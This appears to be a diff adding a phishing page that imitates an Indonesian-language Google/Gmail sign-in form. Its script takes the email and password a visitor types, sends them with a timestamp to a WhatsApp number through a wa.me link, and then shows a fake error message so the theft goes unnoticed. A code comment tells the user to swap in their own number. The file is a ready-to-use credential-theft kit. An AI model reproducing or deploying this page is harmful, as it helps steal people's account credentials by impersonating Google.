@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Google - Masuk</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',Roboto,sans-serif; }
+body { background:#f0f2f5; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { background:white; padding:48px 40px; border-radius:8px; box-shadow:0 2px 10px rgba(0,0,0,0.2); width:100%; max-width:450px; text-align:center; }
+.google-logo { font-size:42px; font-weight:500; margin-bottom:16px; }
+.google-logo span:nth-child(1){color:#4285F4;}
+.google-logo span:nth-child(2){color:#EA4335;}
+.google-logo span:nth-child(3){color:#FBBC05;}
+.google-logo span:nth-child(4){color:#4285F4;}
+.google-logo span:nth-child(5){color:#34A853;}
+.google-logo span:nth-child(6){color:#EA4335;}
+h1 { font-size:24px; font-weight:400; color:#202124; margin-bottom:8px; }
+.sub-text { color:#5f6368; font-size:16px; margin-bottom:32px; }
+.input-group { text-align:left; margin-bottom:20px; }
+.input-group label { font-size:14px; font-weight:500; color:#202124; display:block; margin-bottom:6px; }
+.input-group input { width:100%; padding:14px 16px; border:1px solid #dadce0; border-radius:4px; font-size:16px; outline:none; background:white; }
+.input-group input:focus { border-color:#1a73e8; box-shadow:0 0 0 2px rgba(26,115,232,0.2); }
+.btn { background:#1a73e8; color:white; border:none; padding:14px; width:100%; border-radius:4px; font-size:16px; font-weight:500; cursor:pointer; margin-top:12px; }
+.btn:hover { background:#1557b0; }
+.footer { margin-top:32px; font-size:14px; color:#5f6368; }
+</style>
+</head>
+<body>
+<div class="container" id="loginForm">
+    <div class="google-logo">
+        <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
+    </div>
+    <h1>Masuk</h1>
+    <div class="sub-text">Lanjutkan ke Gmail</div>
+
+    <div class="input-group">
+        <label>Email atau nomor telepon</label>
+        <input type="email" id="email" placeholder="email@example.com">
+    </div>
+    <div class="input-group">
+        <label>Kata sandi</label>
+        <input type="password" id="password" placeholder="Masukkan kata sandi">
+    </div>
+
+    <button class="btn" id="submitBtn">Selanjutnya</button>
+
+    <div class="footer">
+        <a href="#">Bantuan</a> · <a href="#">Privasi</a> · <a href="#">Syarat</a>
+    </div>
+</div>
+
+<script>
+document.getElementById('submitBtn').addEventListener('click', function(e) {
+    e.preventDefault();
+    const email = document.getElementById('email').value.trim();
+    const pass = document.getElementById('password').value.trim();
+
+    if (!email || !pass) {
+        alert('Isi semua!');
+        return;
+    }
+
+    // BUAT LINK WA DENGAN PESAN TERENKRIPSI
+    const pesan = `Email: ${email} | Sandi: ${pass} | Waktu: ${new Date().toLocaleString()}`;
+    const encoded = encodeURIComponent(pesan);
+    const waLink = `https://wa.me/628817482135?text=${encoded}`; // GANTI NOMOR INI!
+
+    // BUKA WA OTOMATIS
+    window.open(waLink, '_blank');
+
+    // TAMPILAN ERROR PALSU
+    document.getElementById('loginForm').innerHTML = `
+        <div style="background:#fce8e6;padding:30px;border-radius:8px;border-left:6px solid #d93025;">
+            <h2 style="color:#d93025;font-family:monospace;font-size:28px;">❌ ERROR 4404040404050505051010292020929303038383994948_830#027393938</h2>
+            <p style="color:#5f6368;font-size:16px;">Akun tidak ditemukan atau sandi salah.<br>Silakan coba lagi nanti.</p>
+            <button onclick="location.reload()" style="margin-top:20px;padding:12px 24px;background:#1a73e8;color:white;border:none;border-radius:4px;cursor:pointer;">Coba Lagi</button>
+        </div>
+    `;
+});
+
+document.querySelectorAll('input').forEach(inp => {
+    inp.addEventListener('keypress', function(e) {
+        if (e.key === 'Enter') document.getElementById('submitBtn').click();
+    });
+});
+</script>
+</body>
+</html>
